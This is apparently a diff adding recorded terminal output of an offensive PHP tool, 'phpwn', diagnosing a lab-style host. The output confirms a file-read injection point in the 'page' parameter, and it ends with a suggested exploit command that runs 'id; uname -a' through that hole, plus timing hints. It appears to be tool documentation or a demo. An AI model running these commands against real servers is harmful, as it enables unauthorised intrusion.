@@ -1,0 +1,28 @@
+$ phpwn diagnose http://10.10.11.42/ --max-params 6
+
+    ␛[90m[00:00.0]␛[0m ␛[90m·␛[0m ␛[90mserver       Apache/2.4.62 (Debian)␛[0m
+    ␛[90m[00:00.0]␛[0m ␛[90m·␛[0m ␛[90mphp          8.1.29 (vulnerable: EOL branch, no fix was released)␛[0m
+    ␛[90m[00:00.0]␛[0m ␛[90m·␛[0m ␛[90mos           linux (by headers)␛[0m
+    ␛[90m[00:00.0]␛[0m ␛[90m·␛[0m ␛[90msink probe via query␛[0m
+    ␛[90m[00:00.2]␛[0m ␛[90m·␛[0m ␛[90mparam page        confirmed (+38% vs baseline)␛[0m
+    ␛[90m[00:00.3]␛[0m ␛[90m·␛[0m ␛[90mparam file        ignored (identical 4172B)␛[0m
+    ␛[90m[00:00.3]␛[0m ␛[90m·␛[0m ␛[90mparam path        ignored (identical 4172B)␛[0m
+    ␛[90m[00:00.3]␛[0m ␛[90m·␛[0m ␛[90mparam view        ignored (identical 4172B)␛[0m
+    ␛[90m[00:00.4]␛[0m ␛[90m·␛[0m ␛[90mparam template    ignored (identical 4172B)␛[0m
+    ␛[90m[00:00.4]␛[0m ␛[90m·␛[0m ␛[90mparam include     ignored (identical 4172B)␛[0m
+
+   ␛[37m🌐␛[0m ␛[37mserver     ␛[0m␛[97mApache/2.4.62 (Debian)␛[0m
+   ␛[37m🐘␛[0m ␛[37mphp        ␛[0m␛[97m8.1.29␛[0m
+   ␛[37m📦␛[0m ␛[37mos         ␛[0m␛[97mlinux␛[0m
+   ␛[37m📄␛[0m ␛[37msink       ␛[0m␛[38;5;154mfile read confirmed␛[0m
+
+  ␛[97;1mparam           via     result        delta␛[0m
+  ␛[38;5;154mpage            query   confirmed     +38%␛[0m   ␛[90mfile read proven␛[0m
+  ␛[37mfile            query   ignored        +0%␛[0m   ␛[90midentical to baseline␛[0m
+  ␛[37mpath            query   ignored        +0%␛[0m   ␛[90midentical to baseline␛[0m
+  ␛[37mview            query   ignored        +0%␛[0m   ␛[90midentical to baseline␛[0m
+  ␛[37mtemplate        query   ignored        +0%␛[0m   ␛[90midentical to baseline␛[0m
+  ␛[37minclude         query   ignored        +0%␛[0m   ␛[90midentical to baseline␛[0m
+
+  ␛[36m→ ␛[0mnext: phpwn exploit http://10.10.11.42/ --lfi-param page -c 'id; uname -a'
+  ␛[36m→ ␛[0mif the window misses, raise --rounds, --window and --chunk-delay
